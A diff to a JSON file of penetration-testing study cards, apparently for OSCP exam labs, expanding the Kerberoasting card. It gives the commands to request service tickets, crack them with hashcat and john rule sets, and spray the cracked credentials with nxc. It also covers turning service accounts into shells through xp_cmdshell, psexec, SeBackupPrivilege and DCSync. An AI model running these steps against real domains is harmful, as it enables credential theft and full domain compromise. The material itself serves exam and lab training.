@@ -21925,15 +21925,13 @@
   "id": "v3-ad-3",
   "phase": "AD Set: 6 Spray & Paths",
   "title": "Kerberoasting",
-  "description": "Request TGS tickets for accounts with SPNs, crack offline. Service accounts often have weak passwords. This is the #1 AD attack on the OSCP.",
+  "description": "The whole technique: request every SPN account's TGS, crack it escalating through rules, then cash the cracked service account in - Loot, spray, BloodHound - and use what its SPN says it runs.",
   "commands": [
    {
     "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -request -outputfile kerberoast.txt",
-    "explanation": "Requests a TGS for every user account carrying an SPN and writes the hashes to kerberoast.txt. $DC_IP because this asks the domain, not a host"
-   },
-   {
-    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt",
-    "explanation": "Mode 13100 is TGS-REP. Plain rockyou cracks most exam service accounts, so run this before anything fancier"
+    "explanation": "Requests a TGS for every user account carrying an SPN and writes the hashes to kerberoast.txt. \"[-] CCache file is not found. Skipping...\" is normal - no Kerberos ticket is loaded, so it uses the password. A hash cred active turns this into -hashes :NT",
+    "section": "REQUEST",
+    "env": "kali"
    }
   ],
   "links": [
@@ -22001,7 +21999,7 @@
   "decision": [
    {
     "set": "done_find",
-    "when": "Hashes obtained and at least one cracked - take the new credential back through the new-credential loop. Record it in Evidence, then: AS-REP Roasting."
+    "when": "Hashes obtained and at least one cracked - do the ONCE CRACKED steps (Loot, spray, BloodHound) and use the SPN type. Record it in Evidence, then: AS-REP Roasting."
    },
    {
     "set": "done_none",
@@ -22010,7 +22008,7 @@
    },
    {
     "set": "review",
-    "when": "Hashes obtained but the wordlist exhausted - keep them, run a rules pass in the background, and work another path meanwhile."
+    "when": "Hashes obtained but rockyou exhausted - start the rules lines (best66, rockyou-30000, OneRuleToRuleThemAll) in another terminal, and work another path meanwhile."
    },
    {
     "set": "blocked",
@@ -22019,31 +22017,168 @@
   ],
   "alternatives": [
    {
+    "cmd": "sudo timedatectl set-ntp off && sudo net time set -S $DC_IP && date",
+    "explanation": "KRB_AP_ERR_SKEW: your clock is more than five minutes off the DC. Sync to it, then re-run the request (ntpdate and rdate are not on this Kali; samba net is)",
+    "section": "REQUEST",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "KRB_AP_ERR_SKEW (clock skew too great)",
+    "links": [
+     [
+      "v3-ade-0",
+      "Resolve names and sync time"
+     ]
+    ]
+   },
+   {
     "cmd": "impacket-GetUserSPNs '<DOMAIN>'/'<USER>' -hashes :'<NTHASH>' -dc-ip $DC_IP -request -outputfile kerberoast.txt",
-    "explanation": "The same roast with an NT hash instead of a password - a dumped hash you never cracked still asks the DC for every TGS (mentor session AD06)"
-   },
-   {
-    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
-    "explanation": "The same crack with a rule set, which mutates each wordlist entry",
-    "note": "Run this after the plain pass has exhausted, not instead of it, and leave it in another terminal rather than waiting on it."
-   },
-   {
-    "cmd": "john --format=krb5tgs --wordlist=/usr/share/wordlists/rockyou.txt kerberoast.txt",
-    "explanation": "John with the krb5tgs format, if you prefer it or hashcat has no usable device"
-   },
-   {
-    "cmd": "impacket-GetUserSPNs domain.local/user:password -dc-ip $DC_IP -request -outputfile kerberoast.txt && hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt --force -o cracked.txt 2>/dev/null; echo '=== CRACKED ===' && cat cracked.txt 2>/dev/null",
-    "explanation": "Request and crack in one pipeline, so cracking starts while you work elsewhere",
-    "note": "Errors are redirected away and --force suppresses hashcat's device warnings, so an empty cracked.txt here can mean the request failed rather than the password held. Check kerberoast.txt exists and has content."
+    "explanation": "The same roast with an NT hash instead of a password - a dumped hash you never cracked still asks the DC for every TGS (mentor session AD06)",
+    "section": "REQUEST",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "you only hold an NT hash for the account"
    },
    {
     "cmd": "nxc_plus -t $DC_IP -u user -p 'password' -d domain.local",
     "explanation": "nxc_plus runs Kerberoasting, AS-REP roasting and the delegation check together from one domain credential",
-    "note": "nxc_plus is your own wrapper, not a stock Kali package — see its own card. Everything in the preferred path above is stock."
+    "note": "nxc_plus is your own wrapper, not a stock Kali package — see its own card. Everything in the preferred path above is stock.",
+    "section": "REQUEST",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "you want the roastable accounts flagged alongside everything else nxc_plus finds"
    },
    {
     "cmd": "powershell -ep bypass -f markroast.ps1 -Auto -Scope all",
-    "explanation": "Your own wizard on top of Rubeus.exe (under C:\\Tools): roasts every SPN account, splits RC4 and AES hashes by hashcat mode, prints the crack command"
+    "explanation": "Your own wizard on top of Rubeus.exe (under C:\\Tools): roasts every SPN account, splits RC4 and AES hashes by hashcat mode, prints the crack command",
+    "section": "REQUEST",
+    "env": "windows",
+    "fallback": true,
+    "useWhen": "you are on a domain-joined box and would rather roast from there"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt",
+    "explanation": "Plain rockyou first - it cracks most exam service accounts",
+    "callout": "Status: Exhausted with Recovered: 1/2 = some cracked; the uncracked ones need the rules below",
+    "section": "CRACK",
+    "env": "kali"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best66.rule",
+    "explanation": "Rockyou with best66 - the obvious mutations (Password1!, Summer2024). This Kali ships best66, not best64",
+    "section": "CRACK",
+    "env": "kali"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/rockyou-30000.rule",
+    "explanation": "Heavier: the top 30,000 rockyou-derived rules. Leave it in another terminal",
+    "section": "CRACK",
+    "env": "kali"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt -r /usr/share/john/rules/OneRuleToRuleThemAll.rule",
+    "explanation": "Heaviest: OneRuleToRuleThemAll (52k rules, hashcat format, shipped in the john rules folder). Background it and work another path",
+    "section": "CRACK",
+    "env": "kali"
+   },
+   {
+    "cmd": "hashcat -m 13100 kerberoast.txt --show",
+    "explanation": "Print every hash cracked so far with its plaintext - the user is the name inside $krb5tgs$23$*user$...",
+    "section": "CRACK",
+    "env": "kali"
+   },
+   {
+    "cmd": "john --format=krb5tgs --wordlist=/usr/share/wordlists/rockyou.txt kerberoast.txt",
+    "explanation": "John with the krb5tgs format, if you prefer it or hashcat has no usable device",
+    "section": "CRACK",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "hashcat has no usable device"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "section": "ONCE CRACKED",
+    "explanation": "Every time: add it to Loot as a domain cred (user = the service account, type password, scope domain), then set it as the Active cred"
+   },
+   {
+    "cmd": "nxc_plus -t $ALL_IPS_CSV -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --spray",
+    "explanation": "Spray the cracked service account across the set - every protocol, domain and local pass. (Pwn3d!) is your next foothold",
+    "section": "ONCE CRACKED",
+    "env": "kali"
+   },
+   {
+    "cmd": "nxc smb $ALL_IPS -u '<USER>' -p '<PASS>' -d '<DOMAIN>' --continue-on-success",
+    "explanation": "Plain nxc, same spray",
+    "section": "ONCE CRACKED",
+    "env": "kali",
+    "fallback": true,
+    "useWhen": "nxc_plus is missing or errors"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "section": "ONCE CRACKED",
+    "explanation": "BloodHound: mark the account owned, then read its group memberships and what it is local admin on (First Degree Local Admin, Shortest Paths from Owned)",
+    "links": [
+     [
+      "v3-ad-1",
+      "BloodHound collection"
+     ],
+     [
+      "v4-ad-ref-bhqueries",
+      "BloodHound queries"
+     ]
+    ]
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "section": "SERVICE ACCOUNT TYPES",
+    "explanation": "MSSQLSvc / *sql* → SQL Server on that host, usually as local admin. mssqlclient -windows-auth with the cracked cred, then enable_xp_cmdshell and xp_cmdshell for a shell",
+    "links": [
+     [
+      "v6-exp-mssql",
+      "MSSQL exploitation (xp_cmdshell)"
+     ],
+     [
+      "v3-sa-12",
+      "MSSQL enumeration"
+     ]
+    ]
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "section": "SERVICE ACCOUNT TYPES",
+    "explanation": "HTTP / web* → the IIS app-pool account, usually local admin on the web server. Spray it there: (Pwn3d!) means psexec"
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "section": "SERVICE ACCOUNT TYPES",
+    "explanation": "*backup* → Backup Operators / SeBackupPrivilege, which can read the DC's registry hives and ntds.dit - the domain hashes",
+    "links": [
+     [
+      "v3-wpe-1",
+      "SeBackupPrivilege exploitation"
+     ]
+    ]
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "section": "SERVICE ACCOUNT TYPES",
+    "explanation": "Generic *_svc → check BloodHound: service accounts are often over-privileged, sometimes Domain Admin or holding DCSync rights",
+    "links": [
+     [
+      "v4-ad-ref-bhqueries",
+      "BloodHound queries"
+     ],
+     [
+      "v3-ad-14",
+      "DCSync"
+     ]
+    ]
    }
   ],
   "priority": 2,
@@ -22052,7 +22187,8 @@
     "id": "v4-tool-markkit",
     "label": "markroast / markad"
    }
-  ]
+  ],
+  "workflow": true
  },
  {
   "id": "v3-ad-4",
